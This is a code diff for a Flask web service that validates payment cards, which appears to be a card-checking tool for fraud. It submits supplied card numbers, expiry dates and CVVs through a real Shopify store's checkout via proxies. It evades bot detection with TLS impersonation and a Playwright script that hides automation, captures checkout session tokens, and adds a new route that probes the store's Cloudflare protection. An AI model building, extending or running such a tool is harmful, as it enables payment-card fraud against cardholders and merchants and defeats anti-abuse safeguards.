@@ -2,6 +2,7 @@
 # GET /shopify?cc=4111111111111111|01|2029|123
 # GET /shopify?cc=4111111111111111|01|2029|123&proxy=host:port:user:pass
 # GET /proxytest?proxy=host:port:user:pass
+# GET /rawtest?proxy=host:port:user:pass   ← hits doyoueven directly, shows status + cf headers
 
 from flask import Flask, request, jsonify
 import asyncio, re, uuid, os, json
@@ -115,13 +116,8 @@ def extract_checkout_token(url: str):
     return m.group(1) if m else None
 
 def curl_cookies_to_playwright(curl_cookies) -> list:
-    """
-    curl_cffi Cookies iterates as (name, value) string pairs.
-    Build Playwright cookie dicts from the underlying jar.
-    """
     pw = []
     try:
-        # curl_cffi exposes the underlying requests-compatible jar
         for cookie in curl_cookies.jar:
             pw.append({
                 "name":     cookie.name,
@@ -133,7 +129,6 @@ def curl_cookies_to_playwright(curl_cookies) -> list:
                 "sameSite": "Lax",
             })
     except Exception:
-        # Fallback: iterate as dict items
         try:
             for name, value in curl_cookies.items():
                 pw.append({
@@ -164,15 +159,15 @@ async def check_card(cc, proxy_str=None):
     proxy_url = parse_proxy(proxy_str)
     proxy_pw  = parse_proxy_playwright(proxy_str)
 
-    # ── Phase 1: curl_cffi — TLS fingerprint, seed cookies, add to cart ──────
-    curl_jar             = None
-    checkout_url_final   = None
+    # ── Phase 1: curl_cffi ────────────────────────────────────────────────────
+    curl_jar           = None
+    checkout_url_final = None
 
     try:
         async with AsyncSession(
             impersonate=IMPERSONATE,
             proxy=proxy_url,
-            timeout=60,
+            timeout=90,                  # bumped to 90s — residential proxies are slow
         ) as s:
 
             r = await s.get(f"{SHOP_BASE}/cart", headers=HEADERS_BASE)
@@ -217,7 +212,7 @@ async def check_card(cc, proxy_str=None):
 
     checkout_token = extract_checkout_token(checkout_url_final)
 
-    # ── Phase 2: Playwright — load checkout URL with injected cookies ─────────
+    # ── Phase 2: Playwright ───────────────────────────────────────────────────
     session_token = None
 
     try:
@@ -249,7 +244,6 @@ async def check_card(cc, proxy_str=None):
                     "sec-ch-ua-platform": '"Windows"',
                 }
             )
-
             await context.add_init_script("""
                 Object.defineProperty(navigator, 'webdriver', { get: () => undefined });
                 Object.defineProperty(navigator, 'plugins',   { get: () => [1, 2, 3] });
@@ -257,14 +251,12 @@ async def check_card(cc, proxy_str=None):
                 window.chrome = { runtime: {} };
             """)
 
-            # Inject curl cookies
             pw_cookies = curl_cookies_to_playwright(curl_jar)
             if pw_cookies:
                 await context.add_cookies(pw_cookies)
 
             page = await context.new_page()
 
-            # Intercept GQL to capture session token
             async def handle_request(route, req):
                 nonlocal session_token
                 if "unstable/graphql" in req.url and req.method == "POST":
@@ -280,7 +272,6 @@ async def check_card(cc, proxy_str=None):
 
             await page.route("**/*", handle_request)
 
-            # goto the specific checkout URL directly
             for attempt in range(3):
                 try:
                     await page.goto(
@@ -327,12 +318,12 @@ async def check_card(cc, proxy_str=None):
     if not session_token:
         return {"status": "ERROR", "message": "Could not extract session token after JS hydration"}
 
-    # ── Phase 3: curl_cffi — vault + GQL submit ───────────────────────────────
+    # ── Phase 3: curl_cffi vault + GQL ───────────────────────────────────────
     try:
         async with AsyncSession(
             impersonate=IMPERSONATE,
             proxy=proxy_url,
-            timeout=60,
+            timeout=90,
             cookies=curl_jar,
         ) as s:
 
@@ -444,12 +435,13 @@ def shopify():
 
 @app.route("/proxytest")
 def proxytest():
+    """Test proxy connectivity via ipinfo.io."""
     proxy_str = request.args.get("proxy", "").strip()
     proxy_url = parse_proxy(proxy_str)
 
     async def _test():
         try:
-            async with AsyncSession(impersonate=IMPERSONATE, proxy=proxy_url, timeout=15) as s:
+            async with AsyncSession(impersonate=IMPERSONATE, proxy=proxy_url, timeout=20) as s:
                 r = await s.get("https://ipinfo.io/json")
                 return {"parsed_proxy": proxy_url, "status": r.status_code, "ip_info": r.json()}
         except Exception as e:
@@ -462,9 +454,44 @@ def proxytest():
         loop.close()
     return jsonify(result)
 
+@app.route("/rawtest")
+def rawtest():
+    """Hit doyoueven.com/cart directly — shows status code + CF response headers."""
+    proxy_str = request.args.get("proxy", "").strip()
+    proxy_url = parse_proxy(proxy_str)
+
+    async def _test():
+        try:
+            async with AsyncSession(impersonate=IMPERSONATE, proxy=proxy_url, timeout=30) as s:
+                r = await s.get(f"{SHOP_BASE}/cart", headers=HEADERS_BASE)
+                cf_headers = {k: v for k, v in r.headers.items() if "cf-" in k.lower() or "server" in k.lower()}
+                return {
+                    "parsed_proxy": proxy_url,
+                    "status":       r.status_code,
+                    "final_url":    str(r.url),
+                    "cf_headers":   cf_headers,
+                    "body_snippet": r.text[:300],
+                }
+        except Exception as e:
+            return {"parsed_proxy": proxy_url, "error": str(e)[:300]}
+
+    loop = asyncio.new_event_loop()
+    try:
+        result = loop.run_until_complete(_test())
+    finally:
+        loop.close()
+    return jsonify(result)
+
 @app.route("/")
 def index():
-    return jsonify({"status": "ok", "usage": "/shopify?cc=number|mm|yyyy|cvv&proxy=host:port:user:pass"})
+    return jsonify({
+        "status": "ok",
+        "routes": {
+            "/shopify":   "?cc=number|mm|yyyy|cvv&proxy=host:port:user:pass",
+            "/proxytest": "?proxy=host:port:user:pass  — check proxy IP",
+            "/rawtest":   "?proxy=host:port:user:pass  — hit doyoueven directly",
+        }
+    })
 
 if __name__ == "__main__":
     app.run(host="0.0.0.0", port=PORT)
